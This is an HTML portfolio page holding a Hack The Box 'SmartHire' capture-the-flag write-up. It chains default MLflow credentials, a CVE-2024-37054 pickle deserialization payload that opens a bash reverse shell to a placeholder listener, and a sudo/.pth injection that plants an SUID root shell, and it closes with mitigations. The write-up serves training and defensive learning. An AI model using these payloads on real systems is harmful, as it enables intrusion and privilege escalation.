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" width="120" height="120" alt="Hack The Box SmartHire machine avatar" decoding="async" fetchpriority="high"></div>
+        <div>
+          <p class="hero-k">Hack The Box // Machine write-up</p>
+          <h1>SmartHire<span>.</span></h1>
+          <p class="hero-sub">Medium Linux machine, recon to root, written as a clean command log by <strong>Svfear</strong>.</p>
+        </div>
+      </div>
+      <div class="hero-stats">
+        <div class="stat"><b>Linux</b><i>OS</i></div>
+        <div class="stat hot"><b>Medium</b><i>Difficulty</i></div>
+        <div class="stat"><b>#630</b><i>Machine rank</i></div>
+        <div class="stat"><b>845 XP</b><i>Earned</i></div>
+        <div class="stat"><b>18 May 2026</b><i>Pwned</i></div>
+        <div class="stat"><b>Retired</b><i>Status</i></div>
+      </div>
+    </section>
+    <section class="card" aria-label="Key takeaways">
+      <h2 style="margin-top:0">Key takeaways</h2>
+      <ul class="take">
+        <li><strong>Full chain, external recon to root.</strong> Subdomain discovery, default credentials on an exposed MLflow service, a known deserialization CVE, and a sudo misconfiguration to finish as root.</li>
+        <li><strong>Relevant to real work.</strong> ML tooling left reachable on internal networks, unsafe deserialization (CVE-2024-37054 in MLflow) and over-broad NOPASSWD sudo rules are findings that show up in real estates.</li>
+        <li><strong>Clean reporting.</strong> The write-up keeps every flag redacted and documents the path step by step as a reproducible log.</li>
+      </ul>
+      <div class="chips"><span>Subdomain enumeration</span><span>Web enumeration</span><span>MLflow</span><span>Default credentials</span><span>CVE-2024-37054</span><span>Sudo misconfiguration</span><span>Linux privilege escalation</span><span>Technical reporting</span></div>
+    </section>
+    <div class="card">
+      <nav class="toc"><a href="#s1">1. Reconnaissance &amp; Subdomain Discovery</a><a href="#s2">2. Initial Access</a><a href="#s3">3. Privilege Escalation</a><a href="#achievement">Achievement</a><a href="#references">References</a></nav>
+      <div style="margin-top:8px;color:var(--muted);font-size:14px;">Summary: SmartHire is a Medium-rated Linux machine on Hack The Box (released 16 May 2026, now retired). Recon and subdomain discovery, initial access and privilege escalation are documented below. Flags are redacted.</div>
+      <div style="margin-top:10px;color:var(--muted);font-size:14px;">Skills demonstrated: subdomain and web enumeration, vulnerability research against a known CVE, exploitation of an ML platform, Linux privilege escalation.</div>
+      <div style="margin-top:10px;color:var(--muted);font-size:14px;"><strong>Proof of work:</strong> solved 18 May 2026, machine rank #630, 845 XP, retired machine. See <a href="https://profile.hackthebox.com/profile/019c50c2-1b66-726c-9c02-517ea6343702" rel="noopener">my Hack The Box profile</a>.</div>
+    </div>
+    <pre class="diagram"><span class="dl">ATTACK PATH</span>
+
+  [1] Recon
+      subdomain enumeration
+      │
+      ▼
+  [2] Foothold
+      default MLflow credentials,
+      then unsafe deserialization
+      (CVE-2024-37054)
+      │
+      ▼
+  [3] Root
+      sudo NOPASSWD misconfiguration</pre>
+    <div class="card draft-content">
+<p><strong>TL;DR</strong></p>
+<p>Recon &amp; vhost fuzzing (<code>models.smarthire.htb</code>) → Default MLflow credentials (<code>admin:password</code>) → <a href="https://nvd.nist.gov/vuln/detail/CVE-2024-37054" rel="noopener">CVE-2024-37054</a> (Pickle deserialization RCE via poisoned <code>python_model.pkl</code> artifact) → Foothold as <code>svcweb</code> (watching out for egress blocks) → Privilege escalation to <code>root</code> via group-writable Python plugin directory (<code>.pth</code> file injection in <code>mlflowctl.py</code>).</p>
+<hr />
+    </div>
+    <section id="s1" class="card">
+      <h2>1. Reconnaissance &amp; Subdomain Discovery</h2>
+      <div class="draft-content">
+<p><strong>Target:</strong> <code>smarthire.htb</code> (<code>&lt;TARGET_IP&gt;</code>)</p>
+<p>We begin with initial port and service discovery to establish the attack surface. Only <code>SSH</code> (22) and <code>HTTP</code> (80) are exposed, with <code>HTTP</code> served by Nginx. Because modern web applications frequently host internal tools or dashboards on virtual hosts rather than exposing separate ports, we run host-header fuzzing against <code>smarthire.htb</code>:</p>
+<p>```bash</p>
+<pre><code>ffuf -w /usr/share/seclists/Discovery/DNS/subdomains-top1million-20000.txt \</code></pre>
+<p>-u [<a href="http://smarthire.htb](http://smarthire.htb" rel="noopener">http://smarthire.htb](http://smarthire.htb</a>) \</p>
+<p>-H "Host: FUZZ.smarthire.htb" -ac</p>
+<p>The scan surfaces models.smarthire.htb, which returns 401 Unauthorized with WWW-Authenticate: Basic realm="mlflow". Knowing the realm points directly to an MLflow tracking/artifact server behind HTTP Basic Auth. We add both hostnames to /etc/hosts so curl, Python scripts, and browser requests resolve cleanly:Bashecho "&lt;TARGET_IP&gt; smarthire.htb models.smarthire.htb" | sudo tee -a /etc/hosts</p>
+<p>2. MLflow Access (Default Credentials)models.smarthire.htb runs MLflow 2.14.1 protected by HTTP Basic Authentication. Before spending time brute-forcing or hunting for auth bypasses, we check MLflow's documented factory-default credentials (admin:password):Bashcurl -u admin:password [<a href="http://models.smarthire.htb/](http://models.smarthire.htb/" rel="noopener">http://models.smarthire.htb/](http://models.smarthire.htb/</a>)</p>
+<p>The request succeeds, giving us access to both the MLflow web UI and its REST/artifact APIs under <a href="http://models.smarthire.htb/api/2.0/....3." rel="noopener">http://models.smarthire.htb/api/2.0/....3.</a> Initial Foothold: <a href="https://nvd.nist.gov/vuln/detail/CVE-2024-37054" rel="noopener">CVE-2024-37054</a> (Pickle Deserialization RCE)Vulnerability: Insecure pickle deserialization in mlflow.pyfunc.load_model() affecting MLflow versions prior to 2.14.3 (<a href="https://nvd.nist.gov/vuln/detail/CVE-2024-37054" rel="noopener">CVE-2024-37054</a>). Because Python's pickle module executes arbitrary callables defined in __reduce__ when unpickling untrusted data, replacing a model artifact with a crafted pickle payload yields remote code execution when the application loads that model.Why Foothold Can Feel "Stuck" (and How to Unblock It)If the exploit chain stalls during foothold, it usually comes down to one of three things:No MLflow run/artifact exists yet: MLflow only creates a run and artifact directory (.../artifacts/model/python_model.pkl) after a model is actually registered/logged through the app flow.Wrong RUN_ID or experiment ID: Querying the wrong experiment or grabbing an older run points PUT to a path that isn't loaded during /predict.Outbound egress blocks: Even when RCE executes on the target, a reverse shell on an arbitrary port may be dropped by outbound firewall rules—requiring a bind shell, a listener on a commonly allowed port, or SSH key injection into svcweb's .ssh/authorized_keys.Exploitation StepsStep 1: Register and Trigger Model CreationRegister an account on smarthire.htb and upload a training CSV (train.csv with experience and skills columns). The web application uses your company/registration details to create and log the corresponding model in MLflow.Step 2: Query the MLflow API for the run_idQuery the runs search endpoint to pull the latest run_id:Bashcurl -s -u admin:password -X POST [<a href="http://models.smarthire.htb/api/2.0/mlflow/runs/search](http://models.smarthire.htb/api/2.0/mlflow/runs/search" rel="noopener">http://models.smarthire.htb/api/2.0/mlflow/runs/search](http://models.smarthire.htb/api/2.0/mlflow/runs/search</a>) \</p>
+<p>-H "Content-Type: application/json" \</p>
+<p>-d '{"experiment_ids": ["0"], "max_results": 1}' | jq -r '.runs[0].info.run_id'</p>
+<p>(If experiment 0 is empty, list experiments first via the MLflow API to confirm the active experiment_id and run_id.)Step 3: Build the Malicious Pickle (evil.pkl)Create a pickle file whose __reduce__ method invokes os.system with your payload when loaded:Pythonimport pickle, os</p>
+<pre><code>class Shell:
+def __reduce__(self):
+return (os.system, ('bash -c "bash -i &gt;&amp; /dev/tcp/&lt;LHOST&gt;/&lt;LPORT&gt; 0&gt;&amp;1"',))</code></pre>
+<pre><code>with open('evil.pkl', 'wb') as f:
+f.write(pickle.dumps(Shell()))</code></pre>
+<p>Step 4: Overwrite python_model.pkl via the Artifacts APIUpload evil.pkl to replace the legitimate serialized model artifact for &lt;RUN_ID&gt;:Bashcurl -X PUT --data-binary @evil.pkl \</p>
+<p>-H "Content-Type: application/octet-stream" \</p>
+<p>"[<a href="http://admin:password@models.smarthire.htb/api/2.0/mlflow-artifacts/artifacts/0/](http://admin:password@models.smarthire.htb/api/2.0/mlflow-artifacts/artifacts/0/" rel="noopener">http://admin:password@models.smarthire.htb/api/2.0/mlflow-artifacts/artifacts/0/](http://admin:password@models.smarthire.htb/api/2.0/mlflow-artifacts/artifacts/0/</a>)&lt;RUN_ID&gt;/artifacts/model/python_model.pkl"</p>
+<p>Step 5: Trigger Deserialization via /predictSend an authenticated request to /predict on smarthire.htb using your session cookie so the application loads the poisoned model artifact and triggers Shell.__reduce__():Bashcurl -b "session=&lt;YOUR_SESSION_COOKIE&gt;" -X POST [<a href="http://smarthire.htb/predict](http://smarthire.htb/predict" rel="noopener">http://smarthire.htb/predict](http://smarthire.htb/predict</a>)</p>
+<p>Result: Code execution lands as svcweb (uid=1000, member of mlflowweb and devs).4. Lateral Movement &amp; User FlagOnce you have a working shell as svcweb, check your identity, groups, and user flag:Bashid</p>
+<pre><code>cat ~/user.txt</code></pre>
+      </div>
+    </section>
+    <section id="s2" class="card">
+      <h2>2. Initial Access</h2>
+      <div class="draft-content">
+<pre><code># Flag: [REDACTED]</code></pre>
+<p>If your reverse shell hangs or never connects back due to outbound firewall filtering, pivot immediately to either:SSH key placement: Append your SSH public key to /home/svcweb/.ssh/authorized_keys (if writable) and log in over port 22.Bind shell / alternative port: Test outbound connectivity or bind a local listener if permitted by the environment.5. Privilege Escalation: Python .pth File InjectionVulnerability: sudo misconfiguration allowing passwordless execution of a Python script that adds a group-writable directory to Python's site paths via site.addsitedir().Check sudo privileges as svcweb:Bashsudo -l</p>
+      </div>
+    </section>
+    <section id="s3" class="card">
+      <h2>3. Privilege Escalation</h2>
+      <div class="draft-content">
+<pre><code># Output: (root) NOPASSWD: /usr/bin/python3.10 /opt/tools/mlflow_ctl/mlflowctl.py *</code></pre>
+<p>Root Cause AnalysisInspecting /opt/tools/mlflow_ctl/mlflowctl.py shows it calls site.addsitedir('/opt/tools/mlflow_ctl/plugins/dev') to load plugins. Checking directory permissions shows /opt/tools/mlflow_ctl/plugins/dev is owned by root:devs with group write permissions (drwxrwxr-x), and svcweb belongs to the devs group.In Python, site.addsitedir() scans the target directory for .pth files. Any line starting with import (or import ...; ...) inside a .pth file is executed immediately by the Python interpreter during startup. Because mlflowctl.py runs as root via sudo, any .pth file placed in plugins/dev/ executes with root privileges.ExploitationPlant a .pth file inside /opt/tools/mlflow_ctl/plugins/dev/ that copies /bin/bash to /tmp/rootbash and sets the SUID bit (chmod +s):Bashecho 'import os; os.system("cp /bin/bash /tmp/rootbash &amp;&amp; chmod +s /tmp/rootbash")' &gt; /opt/tools/mlflow_ctl/plugins/dev/evil.pth</p>
+<p>Trigger mlflowctl.py with sudo:Bashsudo /usr/bin/python3.10 /opt/tools/mlflow_ctl/mlflowctl.py status</p>
+<p>Launch the SUID shell (-p preserves elevated privileges in Bash) and read root.txt:Bash/tmp/rootbash -p</p>
+<pre><code>cat /root/root.txt
+# Flag: [REDACTED]</code></pre>
+<p>Summary of Key CommandsPhaseCommand / TechniquePurposeSubdomain Fuzzingffuf -w ... -u <a href="http://smarthire.htb" rel="noopener">http://smarthire.htb</a> -H "Host: FUZZ.smarthire.htb" -acDiscover models.smarthire.htbMLflow Authcurl -u admin:password <a href="http://models.smarthire.htb/Access" rel="noopener">http://models.smarthire.htb/Access</a> MLflow 2.14.1 UI &amp; APIRun LookupPOST /api/2.0/mlflow/runs/search + jqRetrieve target &lt;RUN_ID&gt;Pickle RCEPUT .../python_model.pkl + POST /predictTrigger <a href="https://nvd.nist.gov/vuln/detail/CVE-2024-37054" rel="noopener">CVE-2024-37054</a> as svcwebPrivesc Checksudo -l → /opt/tools/mlflow_ctl/mlflowctl.pySpot NOPASSWD rule &amp; site.addsitedir()Privesc ExploitWrite .pth in plugins/dev/ → sudo ... mlflowctl.py statusEscalate to root via SUID /tmp/rootbashMitigations &amp; Lessons LearnedEliminate Default Credentials &amp; Restrict Internal APIs: Change default credentials (admin:password) immediately, require strong authentication, and isolate MLflow API/artifact endpoints from untrusted network access.Upgrade Vulnerable MLflow Versions &amp; Avoid Unsafe Deserialization (<a href="https://nvd.nist.gov/vuln/detail/CVE-2024-37054" rel="noopener">CVE-2024-37054</a>): Update MLflow to &gt;= 2.14.3 and avoid deserializing untrusted pickle payloads from user-controllable or API-writable artifact stores.Harden Privileged Python Execution &amp; sudo Rules: Never allow group-write permissions (g+w) on directories passed to site.addsitedir() or sys.path for scripts run as root, and avoid wildcard (*) arguments in sudoers entries.</p>
+      </div>
+    </section>
+    <section id="achievement" class="card">
+      <h2>Achievement</h2>
+      <div class="ach" style="display:block">
+        <a class="ach-card" href="https://labs.hackthebox.com/achievement/machine/168485/897" rel="noopener"><img src="data:image/jpeg;base64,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